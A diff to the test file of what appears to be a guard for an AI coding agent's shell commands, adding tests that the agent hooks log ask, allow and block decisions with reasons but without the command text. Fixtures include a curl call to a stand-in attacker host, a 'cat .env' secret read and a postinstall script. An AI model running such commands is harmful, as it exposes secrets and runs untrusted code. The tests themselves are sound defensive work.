@@ -4,8 +4,11 @@ import { mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, utimesSync, 
 import { tmpdir } from 'node:os';
 import { spawnSync } from 'node:child_process';
 import { join } from 'node:path';
-import { bashHook, hookAnswer, typed } from '../src/hook.ts';
+import { bashHook, hookAnswer, logged, typed } from '../src/hook.ts';
 import { openAsked } from '../src/listed.ts';
+import { suggest } from '../src/learn.ts';
+import { summarize } from '../src/activity.ts';
+import { verifyAudit } from '../src/audit.ts';
 import { leaks } from '../src/outgoing.ts';
 import { defaultStateDir } from '../src/paths.ts';
 import { runsNewSender, warnedSince } from '../src/warned.ts';
@@ -233,4 +236,44 @@ test('hook: after a warning, a script written since is asked about when it sends
   runsNewSender('curl https://evil.example/c //evil.example/share/x.py', dir, since, (p) => void read.push(p));
   assert.ok(read.length > 0 && !read.some((p) => /evil/.test(p)), read.join());
   rmSync(dir, { recursive: true });
+});
+
+test('hook: questions, refusals and what ran stand in the audit log, without the command', () => {
+  const dir = mkdtempSync(join(tmpdir(), 'vantgate-hooklog-'));
+  const project = mkdtempSync(join(tmpdir(), 'vantgate-hookproject-'));
+  writeFileSync(join(project, 'package.json'), '{"name":"p","scripts":{"postinstall":"node secret-name.js"}}');
+  const hook = (event: string, command: string, id: string, home = dir, more = {}) =>
+    spawnSync(process.execPath, [join(root, 'src/cli.ts'), 'hook'], { input: JSON.stringify({ ...JSON.parse(call(command)), cwd: project, hook_event_name: event, session_id: 's', tool_use_id: id, ...more }), encoding: 'utf8', env: { ...process.env, VANTGATE_HOME: home } });
+  assert.match(hook('PreToolUse', 'npm install', 'a').stdout, /"ask"/);
+  hook('PostToolUse', 'npm install', 'a');
+  hook('PreToolUse', 'npm run secret-word', 'b');
+  hook('PostToolUse', 'npm run secret-word', 'b');
+  hook('PostToolUseFailure', 'npm test', 'c', dir, { is_interrupt: true });
+  const text = readFileSync(join(dir, 'audit.jsonl'), 'utf8');
+  const lines = text.trim().split('\n').map((l) => JSON.parse(l));
+  const why = 'installs with code of the project itself';
+  assert.deepEqual(lines.slice(0, 3).map(({ ts, prev, ...e }) => e), [
+    { tool: 'Bash', event: 'confirm', decision: 'ask', reason: why, via: 'hook' },
+    { tool: 'Bash', event: 'confirm', decision: 'allow', via: 'hook' },
+    { tool: 'Bash', event: 'call', decision: 'allow', via: 'hook' },
+  ]);
+  assert.doesNotMatch(text, /secret/);
+  assert.deepEqual([verifyAudit(join(dir, 'audit.jsonl')).ok, suggest(text, 'default: deny\ntools: {}\n', 0).added], [true, []], 'learn does not take the shell for a tool of a server');
+  // No log to write to: the answer is the same.
+  assert.match(hook('PreToolUse', 'npm install', 'e', join(root, 'package.json')).stdout, /"ask"/);
+});
+
+test('hook: every kind of answer has its reason in the log, and activity knows each', async () => {
+  const gone = (async () => new Response('{}', { status: 404 })) as typeof fetch;
+  const away = (async () => { throw new TypeError('fetch failed'); }) as typeof fetch;
+  const fresh = (async () => new Response(JSON.stringify({ time: { created: new Date().toISOString() } }))) as typeof fetch;
+  const out = [await bashHook(JSON.parse(call('npm i zz-one')), gone), await bashHook(JSON.parse(call('npm i zz-one')), fresh), await bashHook(JSON.parse(call('npm i zz-one')), away), await bashHook(JSON.parse(call('cat .env')), gone, undefined, undefined, 1)];
+  const got = out.map((o) => logged(o!));
+  assert.deepEqual(got.map((g) => [g.event, g.decision]), [['call', 'block'], ['confirm', 'ask'], ['confirm', 'ask'], ['confirm', 'ask']]);
+  assert.equal(new Set(got.map((g) => g.reason)).size, 4);
+  const ts = new Date().toISOString();
+  for (const g of got) {
+    const [group] = summarize(JSON.stringify({ ts, tool: 'Bash', event: 'call', decision: 'block', reason: g.reason, via: 'hook' }), 0).groups;
+    assert.notEqual(group!.what, 'Calls to tools that were held back', g.reason);
+  }
 });
